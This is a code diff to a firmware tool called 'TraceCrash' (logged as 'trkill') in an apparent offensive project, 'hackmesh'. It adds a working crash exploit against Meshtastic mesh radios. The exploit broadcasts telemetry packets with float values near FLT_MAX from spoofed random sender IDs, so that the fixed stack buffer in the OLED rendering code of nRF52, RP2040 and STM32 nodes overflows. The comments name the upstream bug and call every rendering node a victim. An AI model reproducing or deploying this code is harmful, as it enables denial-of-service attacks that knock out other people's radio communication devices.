@@ -14,6 +14,7 @@
 #include "hackmesh.pb.h"
 #include "hm_log.h"
 #include "meshpkt.h"
+#include "meshtastic/telemetry.pb.h"
 
 namespace hm {
 
@@ -60,7 +61,8 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   vecT_ = cmd.traceroute;
   vecR_ = cmd.routing;
   vecU_ = cmd.union_overflow;
-  if (!vecT_ && !vecR_ && !vecU_) vecT_ = true;
+  vecTel_ = cmd.telemetry_float;
+  if (!vecT_ && !vecR_ && !vecU_ && !vecTel_) vecT_ = true;
   cur_ = 0;
   channel_ = cmd.channel ? (uint8_t)cmd.channel : 0x08;
   keyLen_ = cmd.key.size > sizeof(key_) ? sizeof(key_) : cmd.key.size;
@@ -69,10 +71,11 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   interval_ = cmd.interval_ms ? (int)cmd.interval_ms : 500;
   active_ = true;
   last_ = 0;  // fire on the next tick
-  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d vectors=%s%s%s%s%s", target_,
+  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d vectors=%s%s%s%s%s%s%s", target_,
        randomFrom_ ? "random" : "pinned", channel_, count_, interval_,
-       vecT_ ? "traceroute" : "", (vecT_ && (vecR_ || vecU_)) ? "+" : "",
-       vecR_ ? "routing" : "", (vecR_ && vecU_) ? "+" : "", vecU_ ? "union" : "");
+       vecT_ ? "traceroute" : "", (vecT_ && (vecR_ || vecU_ || vecTel_)) ? "+" : "",
+       vecR_ ? "routing" : "", (vecR_ && (vecU_ || vecTel_)) ? "+" : "",
+       vecU_ ? "union" : "", (vecU_ && vecTel_) ? "+" : "", vecTel_ ? "telemetry" : "");
 }
 
 void TraceCrash::tick() {
@@ -84,11 +87,12 @@ void TraceCrash::tick() {
   // and wedges). Random high-bit id => never 0, never a node it knows.
   uint32_t from = randomFrom_ ? (esp_random() | 0x80000000u) : baseFrom_;
   // Round-robin over the enabled crash vectors, one packet per interval.
-  int n = (vecT_ ? 1 : 0) + (vecR_ ? 1 : 0) + (vecU_ ? 1 : 0);
+  int n = (vecT_ ? 1 : 0) + (vecR_ ? 1 : 0) + (vecU_ ? 1 : 0) + (vecTel_ ? 1 : 0);
   int pick = cur_++ % n;
   if (vecT_ && pick-- == 0) fireOne(from);
   else if (vecR_ && pick-- == 0) fireRouting(from);
   else if (vecU_ && pick-- == 0) fireUnionOverflow(from);
+  else if (vecTel_ && pick-- == 0) fireTelemetryFloat(from);
   if (count_ > 0 && --count_ == 0) active_ = false;
 }
 
@@ -149,6 +153,41 @@ void TraceCrash::fireUnionOverflow(uint32_t from) {
   o.payload = pl;
   o.payloadLen = sizeof(pl);
   o.rawData = true;        // verbatim Data plaintext (malformed on purpose)
+  o.hop = 3;
+  meshSendPacket(bus_, o);
+}
+
+void TraceCrash::fireTelemetryFloat(uint32_t from) {
+  // Upstream #10862 (fixed only on 2.8-dev): EnvironmentTelemetry renders
+  // received metrics on the OLED via String(float) — on nRF52/RP2040/STM32
+  // that's dtostrf into a fixed char[33], and a float near FLT_MAX formats
+  // to ~41 chars -> stack overflow on the render path. ESP32 is immune
+  // (heap String). Broadcast: any node that draws our telemetry dies; the
+  // victim needs a screen showing the telemetry frame.
+  meshtastic_Telemetry t = meshtastic_Telemetry_init_zero;
+  t.time = 1;
+  t.which_variant = meshtastic_Telemetry_environment_metrics_tag;
+  meshtastic_EnvironmentMetrics &m = t.variant.environment_metrics;
+  const float BIG = 3.4e38f;  // just under FLT_MAX
+  m.has_temperature = m.has_relative_humidity = m.has_barometric_pressure = true;
+  m.has_gas_resistance = m.has_voltage = m.has_current = true;
+  m.has_iaq = m.has_distance = m.has_lux = m.has_uv_lux = true;
+  m.temperature = m.relative_humidity = m.barometric_pressure = BIG;
+  m.gas_resistance = m.voltage = m.current = BIG;
+  m.distance = m.lux = m.uv_lux = BIG;
+  m.iaq = 65535;  // uint16 — only the floats hit the dtostrf bug
+  uint8_t pl[128];
+  pb_ostream_t os = pb_ostream_from_buffer(pl, sizeof(pl));
+  if (!pb_encode(&os, meshtastic_Telemetry_fields, &t)) return;
+  MeshSendOpts o;
+  o.to = 0xFFFFFFFFu;      // broadcast — every rendering node is a victim
+  o.from = from;
+  o.channel = channel_;
+  o.key = key_;
+  o.keyLen = keyLen_;
+  o.portnum = 67;          // TELEMETRY_APP
+  o.payload = pl;
+  o.payloadLen = os.bytes_written;
   o.hop = 3;
   meshSendPacket(bus_, o);
 }
